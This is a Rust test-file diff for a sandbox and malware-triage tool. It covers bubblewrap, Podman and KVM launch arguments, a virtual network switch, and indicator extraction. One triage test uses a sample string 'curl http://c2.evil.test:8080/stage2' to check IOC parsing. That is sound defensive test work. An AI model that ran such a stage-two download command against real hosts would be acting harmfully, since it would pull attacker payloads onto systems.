@@ -508,3 +508,183 @@ fn test_seccomp_bpf_and_case_validation_and_html_report() {
     assert!(html.contains("<h1>"));
     assert!(!html.contains("<pre style='background:none"));
 }
+
+#[test]
+fn test_sandbox_headless_ephemeral_and_cgroups() {
+    use volt::sandbox::cgroups::{parse_size_bytes, ResourceLimits};
+
+    assert_eq!(parse_size_bytes("512M").unwrap(), 512 * 1024 * 1024);
+    assert_eq!(parse_size_bytes("2G").unwrap(), 2 * 1024 * 1024 * 1024);
+    let limits = ResourceLimits {
+        max_ram: Some("1G".to_string()),
+        max_cpu: Some("100%".to_string()),
+        max_pids: Some(64),
+        timeout_secs: Some(300),
+    };
+    assert_eq!(limits.parsed_ram_bytes(), Some(1024 * 1024 * 1024));
+
+    let tmp = tempdir().unwrap();
+    let profile = HardwareProfile::virtualbox();
+    let mounts = volt::sandbox::SandboxMounts::prepare(tmp.path(), &profile).unwrap();
+    let launcher = volt::sandbox::SandboxLauncher::new(tmp.path(), profile)
+        .with_headless(true)
+        .with_ephemeral(true);
+    let args = launcher.build_bwrap_args(&mounts, None);
+
+    assert!(!args.iter().any(|a| a == "/tmp/.X11-unix"));
+    assert!(!args.iter().any(|a| a == "/dev/dri"));
+    assert!(!args.iter().any(|a| a == "/run/dbus"));
+    assert!(args.windows(2).any(|w| w[0] == "--tmpfs" && w[1] == "/root"));
+}
+
+#[test]
+fn test_podman_image_sources_cdi_and_args() {
+    use volt::backend::podman::{PodmanImageSource, PodmanLauncher, PodmanOptions};
+
+    assert_eq!(
+        PodmanImageSource::parse("docker.io/alpine:latest").unwrap(),
+        PodmanImageSource::Registry("docker.io/alpine:latest".to_string())
+    );
+    assert_eq!(
+        PodmanImageSource::parse("/tmp/alpine-rootfs.tar.xz").unwrap(),
+        PodmanImageSource::XzArchive(std::path::PathBuf::from("/tmp/alpine-rootfs.tar.xz"))
+    );
+    assert_eq!(
+        PodmanImageSource::parse("./kali.oci.tar").unwrap(),
+        PodmanImageSource::TarArchive(std::path::PathBuf::from("./kali.oci.tar"))
+    );
+
+    let tmp = tempdir().unwrap();
+    let profile = HardwareProfile::dell_latitude();
+    let mounts = volt::sandbox::SandboxMounts::prepare(tmp.path(), &profile).unwrap();
+    let opts = PodmanOptions {
+        cdi_devices: vec!["nvidia.com/gpu=all".to_string()],
+        cdi_dirs: vec!["/etc/cdi".to_string()],
+        headless: true,
+        ephemeral: true,
+        memory: Some("2g".to_string()),
+        cpus: Some("2".to_string()),
+        pids_limit: Some(128),
+        timeout_secs: None,
+    };
+    let launcher = PodmanLauncher::new(
+        "POD-01",
+        tmp.path(),
+        profile,
+        "docker.io/alpine:latest".to_string(),
+        opts,
+    )
+    .with_proxy("socks5h://127.0.0.1:9050");
+
+    let args = launcher.build_run_args(&mounts, None);
+    assert!(args.windows(2).any(|w| w[0] == "--device" && w[1] == "nvidia.com/gpu=all"));
+    assert!(args.windows(2).any(|w| w[0] == "--cdi-spec-dir" && w[1] == "/etc/cdi"));
+    assert!(args.iter().any(|a| a == "--cap-drop=ALL"));
+    assert!(args.iter().any(|a| a == "--read-only"));
+    assert!(args.iter().any(|a| a == "--network=none"));
+    assert!(!args.iter().any(|a| a.contains(".X11-unix")));
+}
+
+#[test]
+fn test_kvm_net_specs_smbios_qmp_filterdump() {
+    use volt::backend::kvm::{KvmLauncher, KvmOptions, VmNetSpec};
+
+    assert_eq!(VmNetSpec::parse("none").unwrap(), VmNetSpec::None);
+    assert_eq!(VmNetSpec::parse("user").unwrap(), VmNetSpec::User);
+    assert_eq!(VmNetSpec::parse("proxy").unwrap(), VmNetSpec::Proxy);
+    assert_eq!(VmNetSpec::parse("switch:lab1").unwrap(), VmNetSpec::Switch("lab1".to_string()));
+    assert_eq!(VmNetSpec::parse("br:br0").unwrap(), VmNetSpec::Bridge("br0".to_string()));
+    assert_eq!(VmNetSpec::parse("bridge:volt-lab").unwrap(), VmNetSpec::Bridge("volt-lab".to_string()));
+    assert_eq!(VmNetSpec::parse("tap:tap0").unwrap(), VmNetSpec::Tap("tap0".to_string()));
+
+    let tmp = tempdir().unwrap();
+    let profile = HardwareProfile::hp_elitedesk();
+    let opts = KvmOptions {
+        vcpus: 4,
+        ram: "4096M".to_string(),
+        snapshot: true,
+        net_specs: vec![
+            "switch:lab1".to_string(),
+            "br:br0".to_string(),
+            "tap:tap2".to_string(),
+            "proxy".to_string(),
+        ],
+        ssh_port: Some(2222),
+        ..Default::default()
+    };
+    let launcher = KvmLauncher::new(
+        "KVM-LAB",
+        tmp.path(),
+        profile,
+        Some(tmp.path().join("disk.qcow2")),
+        opts,
+    )
+    .with_proxy("socks5h://127.0.0.1:9050");
+
+    let args = launcher.build_qemu_args(Some(&tmp.path().join("vm/overlay.qcow2")), None, None).unwrap();
+    let joined = args.join(" ");
+    assert!(joined.contains("-smp 4"));
+    assert!(joined.contains("-m 4096M"));
+    assert!(joined.contains("-snapshot"));
+    assert!(joined.contains("-smbios type=1"));
+    assert!(joined.contains("stream,id=net0,addr.type=unix"));
+    assert!(joined.contains("bridge,id=net1,br=br0"));
+    assert!(joined.contains("tap,id=net2,ifname=tap2"));
+    assert!(joined.contains("user,id=net3,restrict=on"));
+    assert!(joined.contains("filter-dump,id=voltcap0"));
+    assert!(joined.contains("qmp.sock,server,nowait"));
+}
+
+#[tokio::test]
+async fn test_virtual_l2_switch_mac_learning_and_forwarding() {
+    use tokio::io::{AsyncReadExt, AsyncWriteExt};
+    use tokio::net::UnixStream;
+    use volt::network::switch::VirtualSwitch;
+
+    let tmp = tempdir().unwrap();
+    let sock_path = tmp.path().join("lab.sock");
+    let pcap_path = tmp.path().join("switch.pcap");
+    let mut sw = VirtualSwitch::with_socket_path("testlab", sock_path.clone());
+    sw.start(Some(pcap_path.clone())).unwrap();
+
+    let mut vm1 = UnixStream::connect(&sock_path).await.unwrap();
+    let mut vm2 = UnixStream::connect(&sock_path).await.unwrap();
+
+    // Fake Ethernet frame from VM1 (src AA:AA:AA:AA:AA:01 -> broadcast FF:FF:FF:FF:FF:FF)
+    let mut frame = vec![0xffu8; 6];
+    frame.extend_from_slice(&[0xaa, 0xaa, 0xaa, 0xaa, 0xaa, 0x01]);
+    frame.extend_from_slice(&[0x08, 0x00, 0xde, 0xad, 0xbe, 0xef]);
+
+    vm1.write_all(&(frame.len() as u32).to_be_bytes()).await.unwrap();
+    vm1.write_all(&frame).await.unwrap();
+
+    let mut len_buf = [0u8; 4];
+    vm2.read_exact(&mut len_buf).await.unwrap();
+    let recv_len = u32::from_be_bytes(len_buf) as usize;
+    assert_eq!(recv_len, frame.len());
+    let mut recv = vec![0u8; recv_len];
+    vm2.read_exact(&mut recv).await.unwrap();
+    assert_eq!(recv, frame);
+
+    sw.stop();
+    assert!(pcap_path.exists());
+}
+
+#[test]
+fn test_triage_entropy_magic_and_iocs() {
+    use volt::evidence::triage::{classify_magic, extract_iocs_from_text, shannon_entropy};
+    use std::collections::BTreeSet;
+
+    assert_eq!(classify_magic(b"\x7fELF\x02\x01"), "ELF binary");
+    assert_eq!(classify_magic(b"MZ\x90\x00"), "PE/MZ Windows executable");
+    assert!(shannon_entropy(b"AAAAAAAAAA") < 0.1);
+    let pseudo_random: Vec<u8> = (0..=255).collect();
+    assert!(shannon_entropy(&pseudo_random) > 7.9);
+
+    let mut ips = BTreeSet::new();
+    let mut urls = BTreeSet::new();
+    extract_iocs_from_text("curl http://c2.evil.test:8080/stage2 from 45.33.32.156 and 127.0.0.1", &mut ips, &mut urls);
+    assert!(ips.contains("45.33.32.156"));
+    assert!(!ips.contains("127.0.0.1"));
+    assert!(urls.contains("http://c2.evil.test:8080/stage2"));
+}
